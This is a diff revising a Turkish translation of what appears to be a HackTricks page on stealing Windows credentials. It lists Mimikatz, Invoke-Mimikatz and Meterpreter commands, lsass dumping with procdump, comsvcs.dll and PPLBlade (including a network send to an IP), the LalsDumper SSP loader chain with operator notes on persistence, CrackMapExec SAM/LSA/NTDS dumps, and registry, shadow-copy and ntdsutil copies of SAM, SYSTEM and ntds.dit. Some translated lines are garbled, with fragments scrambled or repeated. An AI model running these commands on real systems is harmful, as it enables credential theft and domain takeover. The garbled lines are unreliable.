@@ -1,8 +1,8 @@
-# Windows Kimlik Bilgilerini Çalma
+# <span class="translation-source-anchor" id="stealing-windows-credentials"></span>Windows Kimlik Bilgilerini Çalma
 
 {{#include ../../banners/hacktricks-training.md}}
 
-## Mimikatz ile Kimlik Bilgileri
+## <span class="translation-source-anchor" id="credentials-mimikatz"></span>Mimikatz Kimlik Bilgileri
 
 ```bash
 #Elevate Privileges to extract the credentials
@@ -18,7 +18,7 @@ lsadump::sam
 mimikatz "privilege::debug" "token::elevate" "sekurlsa::logonpasswords" "lsadump::lsa /inject" "lsadump::sam" "lsadump::cache" "sekurlsa::ekeys" "exit"
 ```
 
-**Mimikatz'in yapabildiği diğer şeyleri** [**bu sayfada**](credentials-mimikatz.md)** bulabilirsiniz.**
+**Mimikatz'ın yapabildiği diğer şeyleri** [**bu sayfada**](credentials-mimikatz.md).
 
 ### Invoke-Mimikatz
 
@@ -28,11 +28,11 @@ Invoke-Mimikatz -DumpCreds #Dump creds from memory
 Invoke-Mimikatz -Command '"privilege::debug" "token::elevate" "sekurlsa::logonpasswords" "lsadump::lsa /inject" "lsadump::sam" "lsadump::cache" "sekurlsa::ekeys" "exit"'
 ```
 
-[**Olası kimlik bilgisi korumaları hakkında buradan bilgi edinin.**](credentials-protections.md) **Bu korumalar, Mimikatz'in bazı kimlik bilgilerini çıkarmasını engelleyebilir.**
+[**Bazı olası kimlik bilgisi korumaları hakkında buradan bilgi edinin.**](credentials-protections.md) **Bu korumalar, Mimikatz'ın bazı kimlik bilgilerini çıkarmasını önleyebilir.**
 
-## Meterpreter ile Kimlik Bilgileri
+## <span class="translation-source-anchor" id="credentials-with-meterpreter"></span>Meterpreter ile Kimlik Bilgileri
 
-Kurbanın içinde **parolaları ve hash'leri aramak** için oluşturduğum [**Credentials Plugin**](https://github.com/carlospolop/MSF-Credentials) **'i** kullanın.
+Kurban sistemde **parolaları ve karmaları aramak** için oluşturduğum [**Kimlik Bilgileri Eklentisi'ni**](https://github.com/carlospolop/MSF-Credentials) **kullanın.**
 
 ```bash
 #Credentials from SAM
@@ -51,14 +51,14 @@ mimikatz_command -f "lsadump::lsa /inject"
 mimikatz_command -f "lsadump::sam"
 ```
 
-## AV'yi Atlatma
+## <span class="translation-source-anchor" id="bypassing-av"></span>AV'yi Atlatma
 
 ### Procdump + Mimikatz
 
-[**SysInternals** ](https://docs.microsoft.com/en-us/sysinternals/downloads/sysinternals-suite)**'in Procdump aracı meşru bir Microsoft aracı olduğundan**, Defender tarafından tespit edilmez.\
-Bu aracı **lsass sürecini dökmek**, **dökümü indirmek** ve dökümden **kimlik bilgilerini yerel olarak çıkarmak** için kullanabilirsiniz.
+[**SysInternals** ](https://docs.microsoft.com/en-us/sysinternals/downloads/sysinternals-suite)**tarafından sunulan** **Procdump** meşru bir Microsoft aracı olduğundan Defender tarafından algılanmaz.\
+Bu aracı **lsass sürecinin dökümünü almak**, **dökümü indirmek** ve dökümden **kimlik bilgilerini yerel olarak** **çıkarmak** için kullanabilirsiniz.
 
-[SharpDump](https://github.com/GhostPack/SharpDump) aracını da kullanabilirsiniz.
+[SharpDump](https://github.com/GhostPack/SharpDump)'ı da kullanabilirsiniz.
 
 ```bash:Dump lsass
 #Local
@@ -79,44 +79,44 @@ mimikatz # sekurlsa::logonPasswords
 
 Bu işlem [SprayKatz](https://github.com/aas-n/spraykatz) ile otomatik olarak gerçekleştirilir: `./spraykatz.py -u H4x0r -p L0c4L4dm1n -t 192.168.1.0/24`
 
-**Not**: Bazı **AV** yazılımları, **lsass.exe'yi dump etmek için procdump.exe kullanımını** **kötü amaçlı** olarak **algılayabilir**; bunun nedeni **"procdump.exe" ve "lsass.exe"** dizelerini **algılamalarıdır**. Bu nedenle, **lsass.exe adını** kullanmak **yerine**, procdump'a **argüman** olarak lsass.exe'nin **PID** değerini **vermek** daha **gizlidir**.
+**Not**: Bazı **AV yazılımları** , **lsass.exe'nin dökümünü almak için procdump.exe kullanılmasını** **kötü amaçlı** olarak **algılayabilir** ; bunun nedeni **"procdump.exe" ve "lsass.exe" dizelerini** **algılamalarıdır**. Bu nedenle, lsass.exe'nin PID'sini procdump'a **argüman** olarak **geçirmek** , **"lsass.exe" adını** kullanmaya kıyasla daha **gizlidir** **lsass.exe adını.** **yerine** procdump'a
 
-### **comsvcs.dll** ile lsass'ı dump etme
+### <span class="translation-source-anchor" id="dumping-lsass-with-comsvcsdll"></span>**comsvcs.dll** ile lsass'ın dökümünü alma
 
-`C:\Windows\System32` konumunda bulunan **comsvcs.dll** adlı bir DLL, çökme durumunda **process memory dump etmekten** sorumludur. Bu DLL, `rundll32.exe` kullanılarak çağrılmak üzere tasarlanmış **`MiniDumpW`** adlı bir **function** içerir.\
-İlk iki argümanın kullanımı önemli değildir; üçüncü argüman ise üç bileşene ayrılır. Dump edilecek process'in ID'si ilk bileşeni, dump dosyasının konumu ikinci bileşeni oluşturur; üçüncü bileşen ise kesinlikle **full** kelimesi olmalıdır. Başka seçenek yoktur.\
-Bu üç bileşen ayrıştırıldıktan sonra DLL, dump dosyasını oluşturur ve belirtilen process'in belleğini bu dosyaya aktarır.\
-**comsvcs.dll**, lsass process'ini dump etmek için kullanılabilir; böylece procdump'ı yükleyip çalıştırma ihtiyacı ortadan kalkar. Bu yöntem [https://en.hackndo.com/remote-lsass-dump-passwords/](https://en.hackndo.com/remote-lsass-dump-passwords) adresinde ayrıntılı olarak açıklanmıştır.<sup>[[9]](#references)</sup>
+`C:\Windows\System32` konumunda bulunan **comsvcs.dll** adlı DLL, çökme durumunda **süreç belleğinin dökümünü almaktan** sorumludur. Bu DLL, `rundll32.exe` kullanılarak çağrılmak üzere tasarlanmış **`MiniDumpW`** adlı bir **işlev** içerir.\
+İlk iki argümanın kullanılması önemli değildir; ancak üçüncü argüman üç bileşene ayrılır. Dökümü alınacak sürecin kimliği ilk bileşeni, döküm dosyasının konumu ikinci bileşeni oluşturur; üçüncü bileşen ise kesinlikle **full** sözcüğü olmalıdır. Başka seçenek yoktur.\
+Bu üç bileşen ayrıştırıldıktan sonra DLL, döküm dosyasını oluşturur ve belirtilen sürecin belleğini bu dosyaya aktarır.\
+**comsvcs.dll** , procdump'ı yükleyip çalıştırmaya gerek kalmadan lsass sürecinin dökümünü almak için kullanılabilir. Bu yöntem ayrıntılı olarak [https://en.hackndo.com/remote-lsass-dump-passwords/](https://en.hackndo.com/remote-lsass-dump-passwords) adresinde açıklanmıştır.<sup>[[9]](#references)</sup>
 
-Çalıştırmak için aşağıdaki komut kullanılır:
+Yürütme için aşağıdaki komut kullanılır:
 
 ```bash
 rundll32.exe C:\Windows\System32\comsvcs.dll MiniDump <lsass pid> lsass.dmp full
 ```
 
-**Bu süreci** [**lssasy**](https://github.com/Hackndo/lsassy)** ile otomatikleştirebilirsiniz.**
+[**lssasy**](https://github.com/Hackndo/lsassy) ile **bu süreci otomatikleştirebilirsiniz**.
 
-### **Task Manager ile lsass Dumping**
+### <span class="translation-source-anchor" id="dumping-lsass-with-task-manager"></span>**Task Manager ile lsass dökümü alma**
 
-1. Görev Çubuğu'na sağ tıklayın ve Görev Yöneticisi'ne tıklayın.
-2. Daha fazla ayrıntı'ya tıklayın.
-3. İşlemler sekmesinde "Local Security Authority Process" işlemini bulun.
+1. Görev çubuğuna sağ tıklayın ve Görev Yöneticisi'ne tıklayın
+2. Daha fazla ayrıntı'ya tıklayın
+3. İşlemler sekmesinde "Local Security Authority Process" işlemini bulun
 4. "Local Security Authority Process" işlemine sağ tıklayın ve "Create dump file" seçeneğine tıklayın.
 
-### procdump ile lsass Dumping
+### <span class="translation-source-anchor" id="dumping-lsass-with-procdump"></span>procdump ile lsass dökümü alma
 
-[Procdump](https://docs.microsoft.com/en-us/sysinternals/downloads/procdump), [sysinternals](https://docs.microsoft.com/en-us/sysinternals/) paketinin bir parçası olan, Microsoft tarafından imzalanmış bir ikili dosyadır.
+[Procdump](https://docs.microsoft.com/en-us/sysinternals/downloads/procdump), [sysinternals](https://docs.microsoft.com/en-us/sysinternals/) paketinin bir parçası olan ve Microsoft tarafından imzalanmış bir ikili dosyadır.
 
-Önceden oluşturulmuş tam sistem çökme dump'ı veya erişilebilir bir kullanıcı klasöründe sıkıştırılmış kopyası, çevrimdışı analiz için kimlik bilgilerini içerebilir. `MEMORY.DMP` ve `MEMORY.7z` gibi dosya adları yalnızca inceleme ipuçlarıdır: kaynağı ve erişimi doğrulayın; kullanılabilir veya güncel kimlik bilgileri içerdiğini varsaymayın.
+Önceden alınmış tam sistem çökme dökümü veya erişilebilir bir kullanıcı klasöründe bulunan sıkıştırılmış kopyası, çevrimdışı analiz için kimlik bilgisi verileri içerebilir. `MEMORY.DMP` ve `MEMORY.7z` gibi dosya adları yalnızca inceleme için ipucu niteliğindedir: kaynağını ve erişimi doğrulayın; kullanılabilir veya güncel kimlik bilgileri içerdiğini varsaymayın.
 
 ```
 Get-Process -Name LSASS
 .\procdump.exe -ma 608 lsass.dmp
 ```
 
-## VM snapshot'larından çevrimdışı kimlik bilgisi çıkarma
+## <span class="translation-source-anchor" id="offline-credential-extraction-from-vm-snapshots"></span>VM anlık görüntülerinden çevrimdışı kimlik bilgisi çıkarma
 
-Okunabilir bir VM yedeği, çalışan konuk sisteme veya LSASS'e erişim olmadan da kayıtlı bir **konuk bellek görüntüsü** içerebilir. VMware için `.vmsn` snapshot metadata'sını ve varsa ona eşlik eden `.vmem` dosyasını belirleyin; bunları `.vmdk` disk görüntüsüyle karıştırmayın. `VMkatz`, snapshot veya VM dizini girdilerini ayrıştırarak konuk belleğinden hash'ler ve biletler gibi [Windows oturum açma oturumu kimlik bilgilerini](credentials-mimikatz.md) kurtarabilir. Ayrıca SAM/LSA verileri için sanal diskleri inceleyebilir. Ön koşul, canlı VM'de debug haklarına sahip olmak değil, yedek dosyalarına erişebilmektir.<sup>[[17]](#references)[[18]](#references)</sup>
+Okunabilir bir VM yedeği, çalışan konuk sisteme veya LSASS'a erişim olmasa bile kaydedilmiş bir **konuk bellek görüntüsü** içerebilir. VMware için `.vmsn` anlık görüntü meta verilerini ve varsa eşlik eden `.vmem` dosyasını belirleyin; bunların hiçbirini `.vmdk` disk görüntüsüyle karıştırmayın. `VMkatz`, anlık görüntü veya VM dizini girdilerini ayrıştırır ve konuk belleğinden karmalar ve biletler gibi [Windows oturum açma oturumu kimlik bilgilerini](credentials-mimikatz.md) kurtarabilir. Ayrıca SAM/LSA verileri için sanal diskleri de inceleyebilir. Ön koşul yedek dosyalarına erişimdir; çalışan VM'de hata ayıklama haklarına sahip olmak değil.<sup>[[17]](#references)[[18]](#references)</sup>
 
 ```bash
 vmkatz snapshot.vmsn
@@ -124,78 +124,78 @@ vmkatz --disk disk.vmdk snapshot.vmsn   # Resolve paged-out data when a disk is 
 vmkatz /path/to/vm-directory/          # Discover supported VM files
 ```
 
-Checkpoint örneğinde, bağımsız bir VM snapshot'ından **yerel** Administrator NT hash'i kurtarıldı. Ayrı bir parola yeniden kullanımının doğrulandığı durum dışında bu hash ile domain'e kimlik doğrulaması yapılamaz; yedekten alınan yerel bir hash, kendiliğinden domain kimlik bilgisi değildir. Bellek kısıtlı bir ana makinede VMkatz sayfaları artımlı olarak tarayıp serbest bırakabilir; ancak snapshot'ı daha büyük bir analiz ana makinesine kopyalamak yine de tercih edilebilir.<sup>[[17]](#references)[[18]](#references)</sup>
+Checkpoint'teki örnekte, bağımsız bir VM anlık görüntüsünden **yerel** Yönetici NT karması kurtarıldı. Etki alanında kimlik doğrulaması ancak parola yeniden kullanımının ayrıca doğrulanmasının ardından gerçekleşti; yedekten alınan yerel bir karma, kendiliğinden etki alanı kimlik bilgisi değildir. Bellek kısıtlı bir ana bilgisayarda VMkatz sayfaları artımlı olarak tarayıp serbest bırakabilir; ancak anlık görüntüyü daha büyük bir analiz ana bilgisayarına kopyalamak yine de daha uygun olabilir.<sup>[[17]](#references)[[18]](#references)</sup>
 
-## PPLBlade ile lsass dump'ı alma
+## <span class="translation-source-anchor" id="dumpin-lsass-with-pplblade"></span>PPLBlade ile lsass dökümü alma
 
-[**PPLBlade**](https://github.com/tastypepperoni/PPLBlade), bellek dump'ını obfuscate etmeyi ve diske yazmadan uzak iş istasyonlarına aktarmayı destekleyen bir Protected Process Dumper Tool'dur.
+[**PPLBlade**](https://github.com/tastypepperoni/PPLBlade), bellek dökümünü gizleyebilen ve diske kaydetmeden uzak iş istasyonlarına aktarabilen bir Korumalı İşlem Döküm Aracıdır.
 
 **Temel işlevler**:
 
 1. PPL korumasını atlatma
-2. Defender'ın imza tabanlı algılama mekanizmalarından kaçınmak için bellek dump dosyalarını obfuscate etme
-3. Bellek dump'ını diske yazmadan RAW ve SMB yükleme yöntemleriyle yükleme (fileless dump)
+2. Defender'ın imza tabanlı algılama mekanizmalarından kaçınmak için bellek döküm dosyalarını gizleme
+3. Bellek dökümünü diske kaydetmeden RAW ve SMB yükleme yöntemleriyle yükleme (dosyasız döküm)
 
 ```bash
 PPLBlade.exe --mode dump --name lsass.exe --handle procexp --obfuscate --dumpmode network --network raw --ip 192.168.1.17 --port 1234
 ```
 
-## LalsDumper – SSP tabanlı, MiniDumpWriteDump kullanmadan LSASS dökümü alma
+## <span class="translation-source-anchor" id="lalsdumper--ssp-based-lsass-dumping-without-minidumpwritedump"></span>LalsDumper – MiniDumpWriteDump kullanmadan SSP tabanlı LSASS dökümü alma
 
-Ink Dragon, `MiniDumpWriteDump` çağrısı yapmayan ve bu nedenle bu API üzerindeki EDR hook’larının hiç tetiklenmediği, **LalsDumper** adını verdiği üç aşamalı bir dumper kullanıyor:<sup>[[3]](#references)</sup>
+Ink Dragon, `MiniDumpWriteDump` işlevini hiç çağırmayan ve böylece bu API üzerindeki EDR kancalarını devre dışı bırakan, **LalsDumper** adını verdiği üç aşamalı bir döküm aracı kullanıyor:<sup>[[3]](#references)</sup>
 
-1. **Stage 1 loader (`lals.exe`)** – `fdp.dll` içinde 32 küçük `d` karakterinden oluşan bir placeholder arar, bunu `rtu.txt` dosyasının mutlak yolu ile değiştirir, yamalanmış DLL’i `nfdp.dll` olarak kaydeder ve `AddSecurityPackageA("nfdp","fdp")` çağrısını yapar. Böylece **LSASS**, kötü amaçlı DLL’i yeni bir Security Support Provider (SSP) olarak yüklemeye zorlanır.
-2. **LSASS içindeki Stage 2** – LSASS `nfdp.dll` dosyasını yüklediğinde DLL, `rtu.txt` dosyasını okur, her byte’ı `0x20` ile XOR’lar ve yürütmeyi devretmeden önce kodu çözülmüş blob’u belleğe eşler.
-3. **Stage 3 dumper** – Eşlenen payload, hash’lenmiş API adlarından çözümlenen **direct syscalls** kullanarak MiniDump mantığını yeniden uygular (`seed = 0xCD7815D6; h ^= (ch + ror32(h,8))`). `Tom` adlı özel bir export `%TEMP%\<pid>.ddt` dosyasını açar, sıkıştırılmış bir LSASS dump’ını dosyaya yazar ve handle’ı kapatır; böylece exfiltration daha sonra yapılabilir.
+1. **1. aşama yükleyicisi (`lals.exe`)** – `fdp.dll` içinde 32 küçük `d` karakterinden oluşan bir yer tutucu arar, bunu `rtu.txt` dosyasının mutlak yolu ile değiştirir, yamalanmış DLL'yi `nfdp.dll` olarak kaydeder ve `AddSecurityPackageA("nfdp","fdp")` çağrısını yapar. Böylece **LSASS** , kötü amaçlı DLL'yi yeni bir Güvenlik Destek Sağlayıcısı (SSP) olarak yüklemeye zorlanır.
+2. **LSASS içindeki 2. aşama** – LSASS `nfdp.dll` dosyasını yüklediğinde DLL, `rtu.txt` dosyasını okur, her baytı `0x20` ile XOR işleminden geçirir ve yürütmeyi devretmeden önce kodu çözülmüş blob'u belleğe eşler.
+3. **3. aşama döküm aracı** – belleğe eşlenen yük, karma API adlarından çözümlenen **doğrudan sistem çağrılarını** kullanarak MiniDump mantığını yeniden uygular (`seed = 0xCD7815D6; h ^= (ch + ror32(h,8))`). `Tom` adlı özel bir dışa aktarma, `%TEMP%\<pid>.ddt` dosyasını açar, sıkıştırılmış LSASS dökümünü dosyaya aktarır ve tanıtıcıyı kapatır; böylece dışarı sızdırma işlemi daha sonra gerçekleştirilebilir.
 
-Operator notları:
+Operatör notları:
 
-* `lals.exe`, `fdp.dll`, `nfdp.dll` ve `rtu.txt` dosyalarını aynı dizinde tutun. Stage 1, hard-coded placeholder’ı `rtu.txt` dosyasının mutlak yolu ile değiştirir; bu nedenle dosyaları farklı konumlara koymak zinciri bozar.
-* Kayıt işlemi, `nfdp` değerinin `HKLM\SYSTEM\CurrentControlSet\Control\Lsa\Security Packages` konumuna eklenmesiyle yapılır. LSASS’in SSP’yi her açılışta yeniden yüklemesi için bu değeri kendiniz ekleyebilirsiniz.
-* `%TEMP%\*.ddt` dosyaları sıkıştırılmış dumplardır. Dosyaları yerel olarak açın, ardından credential extraction için Mimikatz/Volatility araçlarına verin.
-* `AddSecurityPackageA` çağrısının başarılı olması için `lals.exe` admin/SeTcb haklarıyla çalıştırılmalıdır; çağrı döndüğünde LSASS, sahte SSP’yi şeffaf biçimde yükler ve Stage 2’yi yürütür.
-* DLL’i diskten silmek, LSASS’ten kaldırmaz. Ya registry girdisini silip LSASS’i yeniden başlatın (reboot) ya da long-term persistence için bırakın.
+* `lals.exe`, `fdp.dll`, `nfdp.dll` ve `rtu.txt` dosyalarını aynı dizinde tutun. 1. aşama, sabit kodlanmış yer tutucuyu `rtu.txt` dosyasının mutlak yolu ile değiştirir; bu nedenle dosyaları ayırmak zinciri bozar.
+* Kayıt işlemi, `nfdp` değerinin `HKLM\SYSTEM\CurrentControlSet\Control\Lsa\Security Packages` konumuna eklenmesiyle yapılır. Her önyüklemede LSASS'nin SSP'yi yeniden yüklemesini sağlamak için bu değeri kendiniz ekleyebilirsiniz.
+* `%TEMP%\*.ddt` dosyaları sıkıştırılmış dökümlerdir. Dosyaları yerel olarak açın, ardından kimlik bilgilerini çıkarmak için Mimikatz/Volatility araçlarına verin.
+* `lals.exe`'yi çalıştırmak için `AddSecurityPackageA` çağrısının başarılı olması amacıyla yönetici/SeTcb izinleri gerekir; çağrı döndüğünde LSASS, zararlı SSP'yi şeffaf biçimde yükler ve 2. aşamayı yürütür.
+* DLL'yi diskten silmek, onu LSASS'den kaldırmaz. Kayıt defteri girdisini silip LSASS'yi yeniden başlatın (bilgisayarı yeniden başlatın) ya da uzun süreli kalıcılık için bırakın.
 
 ## CrackMapExec
 
-### SAM hash’lerini Dump etme
+### <span class="translation-source-anchor" id="dump-sam-hashes"></span>SAM karmalarını dök
 
 ```
 cme smb 192.168.1.0/24 -u UserNAme -p 'PASSWORDHERE' --sam
 ```
 
-### LSA sırlarının dökümü
+### <span class="translation-source-anchor" id="dump-lsa-secrets"></span>LSA sırlarını dök
 
 ```
 cme smb 192.168.1.0/24 -u UserNAme -p 'PASSWORDHERE' --lsa
 ```
 
-### Hedef DC'den NTDS.dit'i dump et
+### <span class="translation-source-anchor" id="dump-the-ntdsdit-from-target-dc"></span>Hedef DC'den NTDS.dit dosyasını dök
 
 ```
 cme smb 192.168.1.100 -u UserNAme -p 'PASSWORDHERE' --ntds
 #~ cme smb 192.168.1.100 -u UserNAme -p 'PASSWORDHERE' --ntds vss
 ```
 
-### Hedef DC'den NTDS.dit parola geçmişini dump et
+### <span class="translation-source-anchor" id="dump-the-ntdsdit-password-history-from-target-dc"></span>Hedef DC'den NTDS.dit parola geçmişini dök
 
 ```
 #~ cme smb 192.168.1.0/24 -u UserNAme -p 'PASSWORDHERE' --ntds-history
 ```
 
-### Her NTDS.dit hesabının pwdLastSet özniteliğini göster
+### <span class="translation-source-anchor" id="show-the-pwdlastset-attribute-for-each-ntdsdit-account"></span>Her NTDS.dit hesabı için pwdLastSet özniteliğini göster
 
 ```
 #~ cme smb 192.168.1.0/24 -u UserNAme -p 'PASSWORDHERE' --ntds-pwdLastSet
 ```
 
-## SAM ve SYSTEM Dosyalarını Çalma
+## <span class="translation-source-anchor" id="stealing-sam--system"></span>SAM ve SYSTEM dosyalarını çalma
 
-Bu dosyalar _C:\windows\system32\config\SAM_ ve _C:\windows\system32\config\SYSTEM_ konumlarında **bulunmalıdır**. Ancak **korundukları için bunları normal bir şekilde kopyalayamazsınız**.
+Bu dosyalar _C:\windows\system32\config\SAM_ ve _C:\windows\system32\config\SYSTEM._ konumlarında **bulunmalıdır** . Ancak **korumalı oldukları için bunları sıradan bir şekilde kopyalayamazsınız** .
 
-### Registry'den
+### <span class="translation-source-anchor" id="from-registry"></span>Kayıt Defterinden
 
-Bu dosyaları çalmanın en kolay yolu, Registry'den bir kopyalarını almaktır:
+Bu dosyaları çalmanın en kolay yolu, kayıt defterinden bir kopyasını almaktır:
 
 ```
 reg save HKLM\sam sam
@@ -203,22 +203,22 @@ reg save HKLM\system system
 reg save HKLM\security security
 ```
 
-**Bu dosyaları** Kali makinenize **indirin** ve şu komutu kullanarak **hash'leri çıkarın**:
+Bu dosyaları Kali makinenize **indirin** ve **hash'leri çıkarın** :
 
 ```
 samdump2 SYSTEM SAM
 impacket-secretsdump -sam sam -security security -system system LOCAL
 ```
 
-### Birim Gölge Kopyası
+### <span class="translation-source-anchor" id="volume-shadow-copy"></span>Birim Gölge Kopyası
 
 Bu hizmeti kullanarak korumalı dosyaları kopyalayabilirsiniz. Yönetici olmanız gerekir.
 
-Okunabilir bir ağ paylaşımında zaten kullanıma sunulmuş anlık görüntüleri kullanan farklı bir iş akışı için [SMB Önceki Sürümler](../../network-services-pentesting/pentesting-smb/#read-previous-versions-exposed-by-a-share) bölümüne bakın.
+Okunabilir bir ağ paylaşımında zaten kullanıma sunulmuş anlık görüntüleri kullanan farklı bir iş akışı için [SMB Previous Versions](../../network-services-pentesting/pentesting-smb/#read-previous-versions-exposed-by-a-share) bölümüne bakın.
 
-#### vssadmin kullanımı
+#### <span class="translation-source-anchor" id="using-vssadmin"></span>vssadmin kullanımı
 
-vssadmin ikilisi yalnızca Windows Server sürümlerinde kullanılabilir
+vssadmin ikili dosyası yalnızca Windows Server sürümlerinde kullanılabilir.
 
 ```bash
 vssadmin create shadow /for=C:
@@ -233,7 +233,7 @@ copy \\?\GLOBALROOT\Device\HarddiskVolumeShadowCopy8\windows\ntds\ntds.dit C:\Ex
 mklink /d c:\shadowcopy \\?\GLOBALROOT\Device\HarddiskVolumeShadowCopy1\
 ```
 
-Ancak aynı işlemi **Powershell** üzerinden de yapabilirsiniz. Aşağıda **SAM dosyasının nasıl kopyalanacağına** dair bir örnek verilmiştir (kullanılan sürücü "C:" ve dosya C:\users\Public konumuna kaydedilir); ancak bunu korumalı herhangi bir dosyayı kopyalamak için kullanabilirsiniz:
+Ancak aynı işlemi **Powershell** üzerinden de yapabilirsiniz. Aşağıda **SAM dosyasının nasıl kopyalanacağına** dair bir örnek verilmiştir (kullanılan sabit disk "C:" sürücüsüdür ve dosya C:\users\Public konumuna kaydedilir); ancak bunu korumalı herhangi bir dosyayı kopyalamak için kullanabilirsiniz:
 
 ```bash
 $service=(Get-Service -name VSS)
@@ -246,43 +246,43 @@ cmd /c copy "$($volume.DeviceObject)\windows\ntds\ntds.dit" C:\Users\Public
 $volume.Delete();if($notrunning -eq 1){$service.Stop()}
 ```
 
-Kitaptan kod: [https://0xword.com/es/libros/99-hacking-windows-ataques-a-sistemas-y-redes-microsoft.html](https://0xword.com/es/libros/99-hacking-windows-ataques-a-sistemas-y-redes-microsoft.html)<sup>[[7]](#references)</sup>
+Kitaptan alınan kod: [https://0xword.com/es/libros/99-hacking-windows-ataques-a-sistemas-y-redes-microsoft.html](https://0xword.com/es/libros/99-hacking-windows-ataques-a-sistemas-y-redes-microsoft.html)<sup>[[7]](#references)</sup>
 
 ### Invoke-NinjaCopy
 
-Son olarak, SAM, SYSTEM ve ntds.dit dosyalarının bir kopyasını oluşturmak için [**PS script Invoke-NinjaCopy**](https://github.com/PowerShellMafia/PowerSploit/blob/master/Exfiltration/Invoke-NinjaCopy.ps1) aracını da kullanabilirsiniz.
+Son olarak, SAM, SYSTEM ve ntds.dit dosyalarının kopyasını oluşturmak için [**PS script Invoke-NinjaCopy**](https://github.com/PowerShellMafia/PowerSploit/blob/master/Exfiltration/Invoke-NinjaCopy.ps1) aracını da kullanabilirsiniz.
 
 ```bash
 Invoke-NinjaCopy.ps1 -Path "C:\Windows\System32\config\sam" -LocalDestination "c:\copy_of_local_sam"
 ```
 
-## **Active Directory Kimlik Bilgileri - NTDS.dit**
+## <span class="translation-source-anchor" id="active-directory-credentials---ntdsdit"></span>**Active Directory kimlik bilgileri - NTDS.dit**
 
-**NTDS.dit** dosyası, **Active Directory**'nin kalbi olarak bilinir ve kullanıcı nesneleri, gruplar ve bunların üyelikleri hakkında önemli verileri barındırır. Etki alanı kullanıcılarının **parola hash'leri** bu dosyada saklanır. Bu dosya bir **Extensible Storage Engine (ESE)** veritabanıdır ve **_%SystemRoom%/NTDS/ntds.dit_** konumunda bulunur.
+**NTDS.dit** dosyası, kullanıcı nesneleri, gruplar ve bunların üyelikleri hakkındaki önemli verileri barındıran **Active Directory**'nin kalbi olarak bilinir. Etki alanı kullanıcılarının **parola hash'leri** bu dosyada saklanır. Bu dosya bir **Extensible Storage Engine (ESE)** veritabanıdır ve **_%SystemRoom%/NTDS/ntds.dit_** konumunda bulunur.
 
 Bu veritabanında üç temel tablo bulunur:
 
-- **Data Table**: Kullanıcılar ve gruplar gibi nesnelerin ayrıntılarını depolar.
-- **Link Table**: Grup üyelikleri gibi ilişkileri izler.
-- **SD Table**: Her nesneye ait **güvenlik tanımlayıcıları** burada tutulur ve depolanan nesnelerin güvenliği ile erişim denetimi sağlanır.
+- **Data Table**: Bu tablo, kullanıcılar ve gruplar gibi nesnelere ilişkin ayrıntıları depolar.
+- **Link Table**: Grup üyelikleri gibi ilişkileri takip eder.
+- **SD Table**: Her nesnenin **güvenlik tanımlayıcıları** burada tutulur; böylece depolanan nesnelerin güvenliği ve erişim denetimi sağlanır.
 
-Christoffer Andersson'ın veritabanı katmanına ilişkin araştırması, bu tabloları ve sürüme özgü davranışlarını daha ayrıntılı biçimde açıklar.<sup>[[8]](#references)</sup>
+Christoffer Andersson'ın veritabanı katmanıyla ilgili araştırması, bu tabloları ve sürüme özgü davranışlarını daha ayrıntılı biçimde belgeliyor.<sup>[[8]](#references)</sup>
 
-Windows, bu dosyayla etkileşim kurmak için _Ntdsa.dll_ kullanır ve dosya _lsass.exe_ tarafından kullanılır. Bu nedenle **NTDS.dit** dosyasının **bir kısmı `lsass` belleğinde** bulunabilir (performansı artırmak için **cache** kullanılması sayesinde muhtemelen en son erişilen verileri bulabilirsiniz).
+Windows, bu dosyayla etkileşim kurmak için _Ntdsa.dll_ kullanır; bu dosya _lsass.exe_ tarafından kullanılır. Ardından, **NTDS.dit** dosyasının bir **bölümü** **`lsass`** belleğinde bulunabilir (önbellek kullanımının performansı artırması sayesinde, muhtemelen en son erişilen verileri bulabilirsiniz **önbellek**).
 
-#### NTDS.dit içindeki hash'lerin şifresini çözme
+#### <span class="translation-source-anchor" id="decrypting-the-hashes-inside-ntdsdit"></span>NTDS.dit içindeki hash'lerin şifresini çözme
 
 Hash üç kez şifrelenir:
 
-1. **BOOTKEY** ve **RC4** kullanarak Password Encryption Key'in (**PEK**) şifresini çözün.
-2. **PEK** ve **RC4** kullanarak **hash**'in şifresini çözün.
-3. **DES** kullanarak **hash**'in şifresini çözün.
+1. Parola Şifreleme Anahtarının (**PEK**) şifresini **BOOTKEY** ve **RC4** kullanarak çözün.
+2. **hash** 'i **PEK** ve **RC4** kullanarak çöz.
+3. **hash** 'i **DES** kullanarak çöz.
 
-**PEK**, tüm domain controller'larda **aynı değere** sahiptir; ancak **NTDS.dit** içinde, ilgili domain controller'ın **SYSTEM** hive'ından alınan o denetleyiciye özgü **BOOTKEY** ile **şifrelenmiştir**. Bu nedenle kimlik bilgilerini çıkarmak için hem **NTDS.dit** hem de **SYSTEM** (`C:\Windows\System32\config\SYSTEM`) gerekir.
+**PEK** , **her etki alanı denetleyicisinde aynı değere** sahiptir; ancak etki alanı denetleyicisine özgü **şifrelenmiş** olarak **NTDS.dit** içinde bulunur **BOOTKEY** ile bu etki alanı denetleyicisinin **SYSTEM** kayıt kovanı kullanılarak şifrelenmiştir. Bu nedenle kimlik bilgilerini çıkarmak için hem **NTDS.dit** hem de **SYSTEM** (`C:\Windows\System32\config\SYSTEM`) gerekir.
 
-Ayrı bir [kernel handle-table redirection tekniği](../../binary-exploitation/windows-kernel-exploitation/file-handle-table-object-redirection.md), VSS kullanmadan zaten açık olan bir NTDS file object'ini kopyalayabilir; ancak domain controller üzerinde keyfi bir kernel read/write primitive gerektirir.<sup>[[16]](#references)</sup>
+Ayrı bir [çekirdek tanıtıcı tablosu yönlendirme tekniği](../../binary-exploitation/windows-kernel-exploitation/file-handle-table-object-redirection.md), VSS olmadan açık durumdaki bir NTDS dosya nesnesini kopyalayabilir; ancak etki alanı denetleyicisinde rastgele bir çekirdek okuma/yazma ilkeli gerektirir.<sup>[[16]](#references)</sup>
 
-### Ntdsutil kullanarak NTDS.dit'i kopyalama
+### <span class="translation-source-anchor" id="copying-ntdsdit-using-ntdsutil"></span>Ntdsutil kullanarak NTDS.dit'i kopyalama
 
 Windows Server 2008'den beri kullanılabilir.
 
@@ -290,49 +290,49 @@ Windows Server 2008'den beri kullanılabilir.
 ntdsutil "ac i ntds" "ifm" "create full c:\copy-ntds" quit quit
 ```
 
-[**volume shadow copy**](#stealing-sam-and-system) hilesini kullanarak **ntds.dit** dosyasını da kopyalayabilirsiniz. **SYSTEM file** dosyasının da bir kopyasına ihtiyacınız olacağını unutmayın (yine, [**registry'den dökümünü alın veya volume shadow copy**](#stealing-sam-and-system) hilesini kullanın).
